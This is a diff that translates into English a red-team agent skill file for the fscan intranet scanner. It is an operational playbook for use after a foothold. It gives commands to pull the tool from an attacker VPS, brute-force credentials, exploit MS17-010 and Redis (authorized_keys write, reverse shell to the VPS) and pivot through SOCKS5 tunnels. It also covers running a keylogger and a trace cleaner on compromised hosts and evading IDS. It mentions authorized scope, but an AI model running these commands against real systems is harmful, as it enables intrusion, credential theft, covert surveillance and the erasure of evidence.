@@ -1,216 +1,218 @@
 ---
 name: fscan-intranet
-description: fscan v2.2.1 内网综合扫描：存活探测、端口/服务识别、28 类弱口令爆破、未授权访问与高危漏洞（MS17-010/SMBGhost）、Redis 利用与 SOCKS5 隧道
-whenToUse: 进入内网（跳板机/WebShell/socks5 隧道）后快速铺开资产面、找弱口令与未授权、把可达性变成可打点
+description: fscan v2.2.1 intranet comprehensive scanning: liveness probing, port/service identification, 28 categories of weak-credential brute-force, unauthorized access and high-risk vulnerabilities (MS17-010/SMBGhost), Redis exploitation and a SOCKS5 tunnel
+whenToUse: After entering the intranet (jump host/WebShell/socks5 tunnel), quickly roll out the asset surface, find weak credentials and unauthorized access, and turn reachability into actionable targets
 role: internal
 enabled: true
 ---
 
-# fscan（内网综合扫描与弱口令/漏洞）
+# fscan (intranet comprehensive scanning with weak credentials/vulnerabilities)
 
-`fscan` = **广度优先的内网普查**：一段 C 段丢进去，几分钟内给出存活主机、开放端口、服务指纹、Web 标题、
-弱口令、未授权访问、高危漏洞。**噪声大**，只适合内网（对互联网目标用外部扫描技能）。
+`fscan` = **breadth-first intranet census**: throw a C-segment at it and within minutes you get live hosts, open ports, service fingerprints, web titles,
+weak credentials, unauthorized access and high-risk vulnerabilities. It is **noisy**, so it only suits intranets (use the external scanning skills for internet targets).
 
-## 与 gogo 的分工
+## Division of labor with gogo
 
 | | fscan | gogo |
 | --- | --- | --- |
-| 定位 | 综合普查 + 爆破 + 利用 | 高性能测绘 + 指纹 + 信息提取 |
-| 噪声 | 大（默认 600 线程 + 爆破 + POC） | 可控（`--opsec`、线程/超时自调） |
-| 先用哪个 | 目标明确、要快速找弱口令与洞 | 大网段先铺面、要指纹和 title |
+| Positioning | Comprehensive census + brute-force + exploitation | High-performance mapping + fingerprints + information extraction |
+| Noise | High (600 threads by default + brute-force + POC) | Controllable (`--opsec`, self-tuned threads/timeouts) |
+| Which first | Clear targets, need weak credentials and vulnerabilities fast | Large segments where the surface must be laid out first and fingerprints/titles are wanted |
 
-**推荐顺序**：先 `gogo` 铺面拿资产清单 → 再 `fscan` 对确认存活的目标做定向爆破与漏洞。
+**Recommended order**: `gogo` first to lay out the surface and get an asset inventory → then `fscan` for targeted brute-force and vulnerability work on confirmed live targets.
 
-## 二进制
+## Binary
 
 ```
-本机 : $DSH_HOME/redteam/toolkit/fscan/fscan          （v2.2.1，含本地插件）
-       $DSH_HOME/redteam/toolkit/fscan/fscan_windows_x64.exe
-       $DSH_HOME/redteam/toolkit/fscan/fscan_linux_arm64
-VPS  : http://<你的VPS_IP>:9100/fscan                     （技能 vps-reverse-shell 的载荷目录）
+Local : $DSH_HOME/redteam/toolkit/fscan/fscan          (v2.2.1, with local plugins)
+        $DSH_HOME/redteam/toolkit/fscan/fscan_windows_x64.exe
+        $DSH_HOME/redteam/toolkit/fscan/fscan_linux_arm64
+VPS   : http://<你的VPS_IP>:9100/fscan                     (the payload directory of skill vps-reverse-shell)
 ```
 
-安装脚本只下载 linux/amd64 的 `fscan`。Windows 与 ARM 文件需自行补上；当前平台只用上面的主文件。
+The install script only downloads the linux/amd64 `fscan`. The Windows and ARM files must be supplied yourself; on the current platform only the main file above is used.
 
-**传到跳板机/目标**（内网扫描必须在能到达内网的位置执行）：
+> **Placeholder convention**: `<你的VPS_IP>` = `<YOUR_VPS_IP>`, `<你的dnslog域名>` = `<your-dnslog-domain>`, `<段>` = `<segment>`. These are literal placeholders left in Chinese on purpose — substitute real values.
+
+**Getting it onto the jump host/target** (intranet scanning must run from a position that can reach the intranet):
 
 ```bash
-# 跳板机上直接下载（VPS 起载荷服务：~/.dsh/redteam/toolkit/vps/vps.sh serve 9100）
+# Download directly on the jump host (start the payload service on the VPS: ~/.dsh/redteam/toolkit/vps/vps.sh serve 9100)
 curl -o fscan http://<你的VPS_IP>:9100/fscan && chmod +x fscan
-# 或从本机经 shells 上传
+# Or upload it from this machine through a shell
 ```
 
-## 纪律（先看这条）
+## Discipline (read this first)
 
-1. **范围**：只用授权清单内的网段；用 `-eh/-ehf` 显式排除办公网、打印机、工控、云元数据（169.254.169.254）。
-2. **别打崩设备**：默认 `-t 600` 对老设备/工控很危险。内网先用 `-t 100 -time 3`，确认设备扛得住再加。
-3. **先无爆破再爆破**：第一轮 `-nobr -nopoc` 只做资产面；确认目标重要性和授权后，第二轮再放开。
-4. **避开蜜罐/IDS**：`-rate` 限速、`-maxpkts` 限量；管理员可能在看着。
-5. **DNSLog 外带**：`-dns -domain <你的dnslog域名>`，别用公共 DNSLog 传敏感数据。
+1. **Scope**: only use segments from the authorized list; use `-eh/-ehf` to explicitly exclude office networks, printers, ICS, and cloud metadata (169.254.169.254).
+2. **Do not knock devices over**: the default `-t 600` is dangerous for legacy devices/ICS. On an intranet start with `-t 100 -time 3` and raise it only once the devices hold up.
+3. **No brute-force first, then brute-force**: the first round is `-nobr -nopoc`, asset surface only; once the target's importance and authorization are confirmed, open it up in a second round.
+4. **Avoid honeypots/IDS**: throttle with `-rate`, cap with `-maxpkts`; administrators may be watching.
+5. **DNSLog exfiltration**: `-dns -domain <你的dnslog域名>`; do not use a public DNSLog to carry sensitive data.
 
-## 标准作业流程（SOP）
+## Standard operating procedure (SOP)
 
 ```bash
-# 0) 确认自己在哪、能到哪
+# 0) Confirm where you are and what you can reach
 ip a; ip route
 
-# 1) 存活普查（最快，先圈定活人）
+# 1) Liveness census (fastest; scope out the live hosts first)
 ./fscan -h 10.0.0.0/24 -m icmp -o alive.txt -nocolor
 
-# 2) 资产面（不爆破、不打 POC，最安静）
+# 2) Asset surface (no brute-force, no POC; quietest)
 ./fscan -h 10.0.0.0/24 -np -nobr -nopoc -t 100 -time 3 -o assets.txt
 
-# 3) Web 优先：把 assets.txt 里的 web 端口交给截图/指纹环节
+# 3) Web first: hand the web ports in assets.txt to the screenshot/fingerprint step
 ./fscan -h 10.0.0.0/24 -p 80,443,8080,8000,8888,9000,7001,9090 -nobr -nopoc -nocolor
 
-# 4) 定向爆破（授权确认后）
+# 4) Targeted brute-force (after authorization is confirmed)
 ./fscan -h 10.0.0.5 -m ssh -user root -pwdf /tmp/pass.txt -t 5
 
-# 5) 高危漏洞与未授权
+# 5) High-risk vulnerabilities and unauthorized access
 ./fscan -h 10.0.0.0/24 -m ms17010,smbghost -nobr
 ./fscan -h 10.0.0.0/24 -p 6379,27017,9200,11211,2181 -nobr -nopoc
 ```
 
-## 参数速查（实测 v2.2.1 `-help`）
+## Parameter quick reference (measured against v2.2.1 `-help`)
 
-**目标**
+**Targets**
 ```
--h  <IP|CIDR|文件|域名>   目标（IP 段文件也吃）
--hf <file>                主机文件        -eh/-ehf  排除主机/排除文件
--u  <URL>  -uf <file>     单 URL / URL 文件     -domain <域名>
-```
-
-**端口与存活**
-```
--p  21,22,80,443,3306,6379,10000-10100    端口（默认内置约 150 个常用端口）
--pf <file>  端口文件        -ep 排除端口
--np         禁用 ping 探测（只扫端口，快）      -ao  仅存活探测
--nsp        禁用网段预筛（大网段提速）          -ntp 禁用 TCP 补充探测
+-h  <IP|CIDR|file|domain>  target (accepts IP-segment files too)
+-hf <file>                 host file        -eh/-ehf  exclude hosts/exclude file
+-u  <URL>  -uf <file>     single URL / URL file     -domain <domain>
 ```
 
-**模式**
+**Ports and liveness**
 ```
--m all        默认全流程（含爆破+POC）
--m icmp       仅存活
--m <插件>     只跑指定服务插件，例如 -m ssh / -m redis / -m smb2 / -m ms17010 / -m netbios
--nobr         禁爆破   -nopoc 禁 POC   -noredis 禁 Redis 利用
-```
-
-**并发与节流**（OPSEC 关键）
-```
--t 600       端口扫描线程        -time 3   端口超时(秒)
--mt 20       模块线程            -wt 5     Web 超时
--gt 0        全局超时(秒)        -retry 3  重试次数
--rate 0      每分钟最大发包数(0=不限)   -maxpkts 0  总发包上限
--num 20      POC 并发            -icmp-rate 0.1  ICMP 速率
+-p  21,22,80,443,3306,6379,10000-10100    ports (~150 common ports built in by default)
+-pf <file>  port file        -ep exclude ports
+-np         disable ping probing (scan ports only; fast)      -ao  liveness probing only
+-nsp        disable segment pre-screening (speeds up large segments)          -ntp disable supplementary TCP probing
 ```
 
-**凭据（爆破）**
+**Modes**
 ```
--user/-pwd      单组账号密码          -userf/-pwdf  字典文件
--upf            用户名:密码 对文件     -usera/-pwda  追加多个（逗号/空格分隔）
--hash/-hashf    NTLM Hash 碰撞        -sshkey       私钥登录
+-m all        default full flow (including brute-force + POC)
+-m icmp       liveness only
+-m <plugin>   run only the given service plugin, e.g. -m ssh / -m redis / -m smb2 / -m ms17010 / -m netbios
+-nobr         disable brute-force   -nopoc disable POC   -noredis disable Redis exploitation
 ```
 
-**利用（拿到就用，注意授权边界）**
+**Concurrency and throttling** (key to OPSEC)
 ```
--rf <pubkey>        Redis 写公钥（写 authorized_keys 拿 SSH）
--rs                Redis Shell        -rwc/-rwf/-rwp  Redis 写入内容/文件/路径
--rsh <ip:port>     反弹 Shell 到指定地址（配合技能 vps-reverse-shell）
+-t 600       port-scan threads        -time 3   port timeout (seconds)
+-mt 20       module threads            -wt 5     Web timeout
+-gt 0        global timeout (seconds)  -retry 3  retry count
+-rate 0      max packets per minute (0=unlimited)   -maxpkts 0  total packet cap
+-num 20      POC concurrency           -icmp-rate 0.1  ICMP rate
+```
+
+**Credentials (brute-force)**
+```
+-user/-pwd      a single account/password pair          -userf/-pwdf  wordlist files
+-upf            username:password pair file              -usera/-pwda  append several (comma/space separated)
+-hash/-hashf    NTLM hash spraying                       -sshkey       log in with a private key
+```
+
+**Exploitation (use it once you have it; mind the authorization boundary)**
+```
+-rf <pubkey>       Redis write public key (write authorized_keys to get SSH)
+-rs                Redis Shell        -rwc/-rwf/-rwp  Redis write content/file/path
+-rsh <ip:port>     call back a shell to the given address (with skill vps-reverse-shell)
 -sc <shellcode>    MS17-010 ShellCode
--local <plugin>    本机插件：systeminfo / keylogger / cleaner 等（在跳板机上跑）
--start-socks5 1080 在跳板机上开 SOCKS5 服务，把内网暴露给本机
--fsh-port 4444     正向 Shell 服务端口
+-local <plugin>    local plugins: systeminfo / keylogger / cleaner etc. (run on the jump host)
+-start-socks5 1080 start a SOCKS5 service on the jump host to expose the intranet to this machine
+-fsh-port 4444     bind-shell service port
 ```
 
-**代理（打隧道后的核心用法）**
+**Proxies (core usage after a tunnel is up)**
 ```
--socks5 127.0.0.1:1080                 走 SOCKS5（suo5 / ssh -D / frp 都行）
+-socks5 127.0.0.1:1080                 use SOCKS5 (suo5 / ssh -D / frp all work)
 -socks5 socks5://user:pass@127.0.0.1:1080
--proxy http://127.0.0.1:8080           走 HTTP 代理
+-proxy http://127.0.0.1:8080           use an HTTP proxy
 ```
 
-**输出**
+**Output**
 ```
--o result.txt    输出文件        -f txt|json|csv   格式
--no              不保存结果      -silent  静默     -nocolor/-nopg  关颜色/进度条
--lang zh|en      语言            -log "base,info,success"   日志级别
--dns             记录 DNS 日志（配合 -domain 做外带检测）
--perf            输出性能统计 JSON
+-o result.txt    output file        -f txt|json|csv   format
+-no              do not save results      -silent  silent     -nocolor/-nopg  disable colors/progress bar
+-lang zh|en      language            -log "base,info,success"   log level
+-dns             record DNS logs (with -domain, for exfiltration detection)
+-perf            output performance statistics JSON
 ```
 
-## 关键场景
+## Key scenarios
 
-### 1. 通过隧道打内网（最常用）
+### 1. Scanning an intranet through a tunnel (most common)
 
 ```bash
-# 前提：已有 socks5（技能 suo5-tunnel，或 vps-reverse-shell 里 ssh -D）
-# 实测验证过：fscan -socks5 会把流量真正送进隧道
+# Prerequisite: a socks5 exists (skill suo5-tunnel, or ssh -D in vps-reverse-shell)
+# Empirically verified: fscan -socks5 really pushes traffic into the tunnel
 ./fscan -h 10.0.0.0/24 -p 22,80,445,3306,6379 -np -nobr -nopoc \
         -socks5 127.0.0.1:1080 -t 50 -time 5 -o intranet.txt
 ```
 
-注意：走代理时线程别开太大（隧道本身是瓶颈），`-t 50` 左右足够。
+Note: when going through a proxy do not open too many threads (the tunnel itself is the bottleneck); around `-t 50` is enough.
 
-### 2. 在跳板机上开隧道给本机用
+### 2. Opening a tunnel on the jump host for this machine to use
 
-跳板机上执行（把内网 10 段暴露到 VPS 的 9100 端口，再 ssh 本地转发回来）：
+Run on the jump host (expose the intranet 10-segment on the VPS's port 9100, then forward it back to local via ssh):
 
 ```bash
-./fscan -start-socks5 1080      # 跳板机:1080 变成 SOCKS5
-# VPS 上反向隧道：ssh -R 9200:127.0.0.1:1080 ubuntu@<你的VPS_IP>
-# 本机：ssh -L 1080:127.0.0.1:9200 ubuntu@<你的VPS_IP>
-# 之后所有工具都能 -socks5 127.0.0.1:1080
+./fscan -start-socks5 1080      # makes pivot-host:1080 a SOCKS5 listener
+# Reverse tunnel on the VPS: ssh -R 9200:127.0.0.1:1080 ubuntu@<你的VPS_IP>
+# This machine: ssh -L 1080:127.0.0.1:9200 ubuntu@<你的VPS_IP>
+# Afterwards every tool can use -socks5 127.0.0.1:1080
 ```
 
-### 3. 拿 Redis 直接要权限
+### 3. Take Redis and get privileges directly
 
 ```bash
-./fscan -h 10.0.0.5 -p 6379 -m redis -rf ~/.ssh/id_rsa.pub     # 写公钥 → ssh 上去
+./fscan -h 10.0.0.5 -p 6379 -m redis -rf ~/.ssh/id_rsa.pub     # write the public key → ssh in
 ./fscan -h 10.0.0.5 -p 6379 -rs                                  # Redis Shell
-./fscan -h 10.0.0.5 -p 6379 -rsh <你的VPS_IP>:9000              # 反弹到 VPS 监听
+./fscan -h 10.0.0.5 -p 6379 -rsh <你的VPS_IP>:9000              # call back to the VPS listener
 ```
 
-### 4. 落到服务器上之后
+### 4. After landing on a server
 
 ```bash
-./fscan -local systeminfo        # 系统信息、环境变量、域控、网卡
-./fscan -local keylogger         # 键盘记录（-keylog-output 指定输出）
-./fscan -local cleaner           # 痕迹清理
+./fscan -local systeminfo        # system info, environment variables, domain controller, NICs
+./fscan -local keylogger         # keylogging (specify output with -keylog-output)
+./fscan -local cleaner           # trace cleanup
 ```
 
-## 结果落库（必须做）
+## Persisting results (mandatory)
 
-fscan 的 txt 输出是分段的，解析后逐条入库：
+fscan's txt output is sectioned; parse it and store each record:
 
 ```bash
-# 每台存活主机
+# Every live host
 redteam_asset_add  { engagement, ip, source: "fscan", tags: ["internal"] }
-# 每个开放端口/服务
-redteam_asset_add  { engagement, ip, port, service, banner }   # 或 asset_link 关联
-# 爆破/未授权成功的凭据与访问
+# Every open port/service
+redteam_asset_add  { engagement, ip, port, service, banner }   # or relate with asset_link
+# Credentials and access from brute-force/unauthorized success
 redteam_credential_add { engagement, host, username, secret_type, secret_ref: "runs/fscan-<段>.txt" }
 redteam_access_add     { engagement, host, username, method: "ssh", privilege, session_ref }
-# 确认的漏洞（必须配 http_evidence 或等价证据）
-redteam_vuln_add   { engagement, target, name: "Redis 未授权访问", severity: "high", evidence_ref }
+# Confirmed vulnerabilities (must be paired with http_evidence or equivalent evidence)
+redteam_vuln_add   { engagement, target, name: "Redis 未授权访问", severity: "high", evidence_ref }   # "Redis 未授权访问" = "Redis unauthorized access"
 ```
 
-**纪律**：`-o` 的输出文件是证据，拷回 `runs/`；不要只在终端里看一眼就算数。
+**Discipline**: the file written by `-o` is evidence — copy it back to `runs/`; do not count a glance at the terminal as done.
 
-## 排障
+## Troubleshooting
 
-| 现象 | 处理 |
+| Symptom | Handling |
 | --- | --- |
-| 扫不动/极慢 | 去掉 `-np`、降 `-t`、加 `-time`；大网段先 `-m icmp` 圈活人 |
-| 全是假开放 | 中间有防火墙/负载均衡回 SYN-ACK，用 `-time` 调大 + `-retry` 复核 |
-| ICMP 失败 | 需要 root/`CAP_NET_RAW`；用 `sudo ./fscan -m icmp`，或改用 `-np` 只扫端口 |
-| 爆破被锁 | 先用 `-usera` 少量试，确认无锁定策略（域账号尤其危险） |
-| 中文乱码 | `-lang en` 或 `export LANG=zh_CN.UTF-8` |
-| 想更安静 | `-nobr -nopoc -nocolor -nopg -t 50 -rate 6000`，必要时 `-silent` |
+| Scans stall/extremely slow | Drop `-np`, lower `-t`, raise `-time`; for large segments scope live hosts with `-m icmp` first |
+| Everything looks falsely open | A firewall/load balancer in between answers SYN-ACK; raise `-time` and re-check with `-retry` |
+| ICMP fails | Requires root/`CAP_NET_RAW`; use `sudo ./fscan -m icmp`, or switch to `-np` and scan ports only |
+| Brute-force got things locked | Try a small amount first with `-usera` and confirm there is no lockout policy (domain accounts are especially dangerous) |
+| Garbled Chinese | `-lang en` or `export LANG=zh_CN.UTF-8` |
+| Want it quieter | `-nobr -nopoc -nocolor -nopg -t 50 -rate 6000`, plus `-silent` if necessary |
 
-## 相关技能
+## Related skills
 
-- `gogo-intranet`：先用它铺面
-- `suo5-tunnel`：WebShell → SOCKS5，给 fscan 提供 `-socks5` 入口
-- `vps-reverse-shell`：`-rsh` 的落地端、载荷投递
-- `webshell-toolkit`：拿到 WebShell 后的管理
+- `gogo-intranet`: lay out the surface with it first
+- `suo5-tunnel`: WebShell → SOCKS5, giving fscan its `-socks5` entry point
+- `vps-reverse-shell`: the landing point for `-rsh` and payload delivery
+- `webshell-toolkit`: managing a WebShell once obtained
